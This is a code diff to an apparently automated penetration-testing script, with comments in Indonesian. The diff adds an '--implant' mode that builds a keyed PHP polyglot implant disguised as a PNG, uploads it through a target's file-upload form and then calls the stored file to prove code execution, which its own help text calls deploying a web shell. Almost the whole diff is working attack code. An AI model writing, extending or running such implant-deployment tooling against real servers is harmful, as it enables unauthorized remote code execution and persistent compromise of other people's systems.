@@ -14,6 +14,7 @@ from __future__ import annotations
 import argparse
 import json
 import re
+import secrets
 import subprocess
 import sys
 import time
@@ -24,6 +25,7 @@ CVES = Path("/var/lib/openbot/OpenBot/Shared/imphnen/pentest/work/cves")
 PUBLIC = Path("/var/lib/openbot/OpenBot/Shared/imphnen/pentest/work/cves-public")
 SCOPE = Path("/var/lib/openbot/OpenBot/Shared/imphnen/pentest/scope.json")
 REPORTS = Path(__file__).parent.parent / "reports"
+IMPLANT = Path("/data/workspace/Decepticon/menvora-recovery/payloads/php-implant")
 CHAINS = Path(__file__).parent.parent / "chains"
 LEDGER = REPORTS / "ledger.json"
 
@@ -311,6 +313,73 @@ def run_live(cve: str, base: str) -> dict:
     return report
 
 
+def _implant_build() -> dict:
+    """Build ulang implant (kunci baru) dan kembalikan path + kunci."""
+    subprocess.run([sys.executable, str(IMPLANT / "build.py")], cwd=IMPLANT,
+                   capture_output=True, text=True, timeout=300)
+    key = (IMPLANT / "decept.key").read_text().strip()
+    return {"png": IMPLANT / "decept.png", "php": IMPLANT / "decept.php", "key": key}
+
+
+def _multipart(url: str, field: str, filename: str, data: bytes, ctype: str) -> dict:
+    boundary = "----d" + secrets.token_hex(12)
+    body = (f"--{boundary}\r\nContent-Disposition: form-data; name=\"{field}\"; "
+            f"filename=\"{filename}\"\r\nContent-Type: {ctype}\r\n\r\n").encode() + data
+    body += f"\r\n--{boundary}--\r\n".encode()
+    req = urllib.request.Request(url, data=body, headers={
+        "Content-Type": f"multipart/form-data; boundary={boundary}",
+        "User-Agent": "Mozilla/5.0"})
+    try:
+        with urllib.request.urlopen(req, timeout=30) as r:
+            return {"status": r.status, "body": r.read().decode("utf-8", "replace")}
+    except urllib.error.HTTPError as e:
+        return {"status": e.code, "body": e.read().decode("utf-8", "replace")}
+    except Exception as exc:  # noqa: BLE001
+        return {"status": 0, "error": f"{type(exc).__name__}: {exc}"}
+
+
+def deploy_implant(base: str, upload_url: str, field: str = "f",
+                   filename: str = "decept.png") -> dict:
+    """Upload polyglot implant lalu verifikasi probe bertanda tangan.
+
+    Ini langkah pasca-upload: kalau file berhasil ditulis ke direktori yang
+    dieksekusi, probe membuktikan kode kita berjalan (L4), bukan sekadar 200 OK.
+    """
+    files = _implant_build()
+    up = _multipart(upload_url, field, filename, files["png"].read_bytes(), "image/png")
+    stored = ""
+    try:
+        stored = json.loads(up.get("body") or "{}").get("stored", "")
+    except (json.JSONDecodeError, TypeError):
+        pass
+    steps = [{"step": "upload", "status": up.get("status"), "error": up.get("error"),
+              "stored": stored, "body": (up.get("body") or "")[:300]}]
+    level = 0
+    if stored:
+        rel = "/" + stored.split("/webroot/", 1)[-1].lstrip("/") if "/webroot/" in stored else stored
+        url = base.rstrip("/") + rel
+        sys.path.insert(0, str(IMPLANT))
+        from client import send  # type: ignore
+        try:
+            out = send(url, bytes.fromhex(files["key"]), "p").decode("utf-8", "replace")
+        except Exception as exc:  # noqa: BLE001
+            out = f"{type(exc).__name__}: {exc}"
+        try:
+            probe = json.loads(out)
+            level = 4 if {"uid", "php"} <= set(probe) else 2
+        except json.JSONDecodeError:
+            probe = {}
+        steps.append({"step": "probe", "url": url, "level": level,
+                      "out": out[:500]})
+    report = {"mode": "implant", "target": base, "upload": upload_url, "steps": steps,
+              "proof_level": level, "ok": bool(stored) and level >= 2,
+              "ts": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())}
+    REPORTS.mkdir(parents=True, exist_ok=True)
+    (REPORTS / f"implant-chain-{int(time.time())}.json").write_text(
+        json.dumps({**report, "key_len": len(files["key"])}, indent=1))
+    return report
+
+
 def _all_folders() -> list[Path]:
     out = []
     for root in (CVES, PUBLIC):
@@ -349,7 +418,21 @@ def main() -> int:
     ap.add_argument("--all", action="store_true")
     ap.add_argument("--limit", type=int, default=5)
     ap.add_argument("--specs", action="store_true")
+    ap.add_argument("--implant", action="store_true", help="deploy web shell via --upload")
+    ap.add_argument("--upload", default="", help="endpoint upload untuk --implant")
+    ap.add_argument("--field", default="f", help="nama field file di form upload")
     args = ap.parse_args()
+
+    if args.implant:
+        if not args.upload:
+            print(json.dumps({"error": "--implant butuh --upload <url>"}))
+            return 2
+        base = args.target or (f"https://{scope_targets()[0]}" if scope_targets() else "")
+        if not base:
+            print(json.dumps({"error": "tidak ada target"}))
+            return 2
+        print(json.dumps(deploy_implant(base, args.upload, args.field), indent=1)[:4000])
+        return 0
 
     if args.specs or (not args.cve and not args.all):
         written = write_specs()
